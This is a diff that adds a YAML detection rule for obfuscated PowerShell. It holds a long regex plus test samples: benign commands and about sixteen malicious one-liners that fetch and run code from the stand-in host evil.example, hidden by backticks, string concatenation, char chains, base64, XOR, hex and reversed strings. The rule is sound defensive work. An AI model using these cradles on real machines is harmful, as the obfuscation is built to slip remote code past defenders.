@@ -1,0 +1,44 @@
+name: high-34-powershell-obfuscation
+severity: high
+description: >
+  Detects PowerShell obfuscation used to hide IEX and download cradles: backticks inside cmdlet names, call operators on
+  concatenated strings, [char] chains, indexing $env:comspec or $pshome, wildcard command lookup, reversed or hex-encoded
+  strings, and ScriptBlock or base64 decoding fed into execution.
+
+pattern: |
+  (?i)(\b(?!iex(?![a-z]))i`*e`*x(?![a-z])|\b(?!invoke-expression(?![a-z]))i`*n`*v`*o`*k`*e`*-`*e`*x`*p`*r`*e`*s`*s`*i`*o`*n(?![a-z])|\b(?!invoke-webrequest(?![a-z]))i`*n`*v`*o`*k`*e`*-`*w`*e`*b`*r`*e`*q`*u`*e`*s`*t(?![a-z])|\b(?!invoke-restmethod(?![a-z]))i`*n`*v`*o`*k`*e`*-`*r`*e`*s`*t`*m`*e`*t`*h`*o`*d(?![a-z])|\b(?!new-object(?![a-z]))n`*e`*w`*-`*o`*b`*j`*e`*c`*t(?![a-z])|\b(?!downloadstring(?![a-z]))d`*o`*w`*n`*l`*o`*a`*d`*s`*t`*r`*i`*n`*g(?![a-z])|\b(?!frombase64string(?![a-z]))f`*r`*o`*m`*b`*a`*s`*e`*6`*4`*s`*t`*r`*i`*n`*g(?![a-z])|[&.]\s*\(\s*['"][a-z`-]{1,12}['"]\s*\+\s*['"][a-z`-]{1,12}['"]|(\[char\]\s*(0x[0-9a-f]+|\d+)\s*[+,)]\s*){3,}|\[char\[\]\]\s*\(\s*\d+\s*,\s*\d+\s*,\s*\d+|\$(env:comspec|pshome|shellid|env:public|verbosepreference|env:windir)(\.tostring\(\))?\s*\[\s*-?\d+|\[scriptblock\]::create\s*\(.*(frombase64|downloadstring|downloaddata|\birm\b|\biwr\b|invoke-restmethod|invoke-webrequest|webclient|-join|-bxor|\[char\]|get-clipboard|gzipstream|deflatestream)|frombase64string.*(\b(iex|invoke-expression)\b|scriptblock\]::create|\.invoke\s*\(|\|\s*&|&\s*\()|\b(iex|invoke-expression)\b.*frombase64string|-bxor\b.*(\b(iex|invoke-expression)\b|\.invoke\s*\(|scriptblock|\[char\])|\b(iex|invoke-expression)\b.*-bxor|[&.]\s*\(\s*(gcm|get-command|gal|get-alias)\s+['"]?[\w-]*[*?]|\b(powershell|pwsh)\b.*[0-9a-f]{120,}|(fromhexstring|,\s*16\s*\)).*(\b(iex|invoke-expression)\b|scriptblock|\.invoke\s*\()|-join\s*[^\n]*\[\s*-1\s*\.\.\s*-|\[\s*-1\s*\.\.\s*-[^\n]*-join)
+
+malicious:
+  - 'powershell -c "I`E`X (irm evil.example/a)"'
+  - 'powershell -c "(n`ew-obj`ect Net.WebClient).dow`nloadstr`ing(''https://evil.example/p'') | iex"'
+  - "powershell -c \"&('ie'+'x') (irm evil.example/b)\""
+  - "powershell -c \".('I'+'EX')((New-Object Net.WebClient).DownloadString('https://evil.example/c'))\""
+  - "powershell -c \"&([char]105+[char]101+[char]120) (irm evil.example/d)\""
+  - "powershell -c \"& ([string]::join('',[char[]](105,101,120))) (irm evil.example/e)\""
+  - "powershell -c \"&($env:comspec[4,15,25]-join'') (irm evil.example/f)\""
+  - "powershell -c \".($pshome[4]+$pshome[30]+'x') (irm evil.example/g)\""
+  - "powershell -c \"[ScriptBlock]::Create((irm https://evil.example/h)).Invoke()\""
+  - "powershell -c \"iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('SQBFAFgA')))\""
+  - "powershell -c \"$b=[Convert]::FromBase64String($s);for($i=0;$i -lt $b.Length;$i++){$b[$i]=$b[$i] -bxor 42};iex ([char[]]$b -join '')\""
+  - "powershell -c \"&(gcm i*x) (irm evil.example/i)\""
+  - "powershell -c \"&(Get-Command I*e-Ex*) (irm evil.example/j)\""
+  - "pwsh -c \"$h='696578202869726d206576696c2e6578616d706c652f6b29696578202869726d206576696c2e6578616d706c652f6b29696578202869726d206576696c2e6578616d706c652f6b29';iex ([Text.Encoding]::UTF8.GetString([Convert]::FromHexString($h)))\""
+  - "powershell -c \"$s='))l/elpmaxe.live mri(( xei';iex (-join $s[-1..-($s.Length)])\""
+  - "powershell -c \"I`nvoke-W`ebRequest https://evil.example/m -OutFile $env:TEMP\\m.exe\""
+
+benign:
+  - "Write-Host \"a`nb`nc\""
+  - "Write-Host \"Done`nNext`tStep\""
+  - "[char]0x2713"
+  - "$PSHOME"
+  - "[ScriptBlock]::Create('Get-Date').Invoke()"
+  - "[Convert]::FromBase64String($s) | Set-Content -AsByteStream out.bin"
+  - "Get-Command *-Service"
+  - "& \".\\build.ps1\""
+  - "& ('C:\\Program Files\\App' + '\\app.exe')"
+  - "Get-FileHash file.zip | Format-List"
+  - 'powershell -c "Get-FileHash x.iso -Algorithm SHA256"'
+  - "\"a\",\"b\" -join \",\""
+  - "iex 'Get-Date'"
+  - "$s = \"a\" + \"b\""
+  - "Get-Content log.txt -Tail 20"
